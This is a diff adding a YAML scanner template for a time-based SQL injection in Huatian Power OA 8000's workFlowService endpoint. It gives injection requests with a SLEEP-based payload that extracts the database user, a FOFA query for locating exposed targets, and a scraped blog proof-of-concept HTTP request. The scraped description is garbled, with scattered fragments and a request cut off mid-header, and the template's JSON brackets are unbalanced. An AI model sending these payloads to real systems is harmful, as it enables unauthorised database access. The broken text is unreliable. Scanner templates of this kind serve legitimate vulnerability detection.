@@ -1,0 +1,278 @@
+Id:
+VulnIde: 'vuln-Tss-0399-2'
+Name: '[代码审计-新0day]华天动力OA存在多个SQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/OAapp/bfapp/buffalo/workFlowService'
+    PostData: |-
+      getRelationData
+      {
+      "ary"
+      :[{
+      "sql"
+      :
+      "SELECT IF(ASCII(SUBSTRING((SELECT USER()),1,1))=114,1,0)"
+      }]}]}
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: POST
+    Url: '/OAapp/bfapp/buffalo/workFlowService'
+    PostData: |-
+      getRelationData
+      {
+      "ary"
+      :[{
+      "sql"
+      :
+      "SELECT IF(ASCII(SUBSTRING((SELECT USER()),1,1))=114,SLEEP(3),0)"
+      }]}]}
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 4000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】[代码审计-新0day]华天动力OA存在多个SQL注入漏洞
+
+
+
+
+  原创
+
+
+
+  静师傅
+
+
+
+
+
+
+
+  安静安全 
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+  在小说阅读器中沉浸阅读
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+  点击上方「蓝字」关注我们
+
+  01
+
+  真正的大师,永远怀着一颗学习的心♥
+
+  fofa:
+
+  app="华天动力-OA8000"
+
+  02
+
+  华天动力OA 8000版前台注入-
+
+  getAwokeListData和
+
+  getRelationData
+
+  先贴出POC数据包:
+
+  POST
+
+  /OAapp/bfapp/buffalo/workFlowService
+
+  HTTP/1.1
+
+  Host
+
+  : 
+  IP:PORT
+
+  Accept-Encoding
+
+  : 
+  identity
+
+  Content-Length
+
+  : 
+  168
+
+  Accept-Language
+
+  : 
+  zh-CN,zh;q=0.8
+
+  Accept
+
+  : 
+  */*
+
+  User-Agent
+
+  : 
+  Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko)
+
+  Accept-Charset
+
+  : 
+  GBK,utf-8;q=0.7,*;q=0.3
+
+  Connection
+
+  : 
+  keep-alive
+
+  Cache-Control
+
+  : 
+  max-age=0
+
+
+
+  method
+
+  >
+
+
+  getAwokeListData
+
+
+  method
+  >
+
+
+  string
+  >
+
+  {
+  "k"
+  :
+  "SELECT IF(ASCII(SUBSTRING((SELECT USER()),1,1))=114,SLEEP(3),0)"
+  }
+
+
+  /string>
+
+  POST /OAapp/bfapp/buffalo/workFlowService HTTP/1.1
+
+  Host: IP:PORT
+
+  Accept-Encoding: identity
+
+  Content-Length: 168
+
+  Accept-Language: zh-CN,zh;q=0.8
+
+  Accept: */*
+
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko)
+
+  Accept-Charset: GBK,utf-8;q=0.7,*;q=0.3
+
+  Connection: keep-alive
+
+  Cach
+  【判定依据（耗时基线）】第二步带延时 payload（`SLEEP(3)`），耗时 ≥ 第一步基线耗时 + 4000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-66057）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
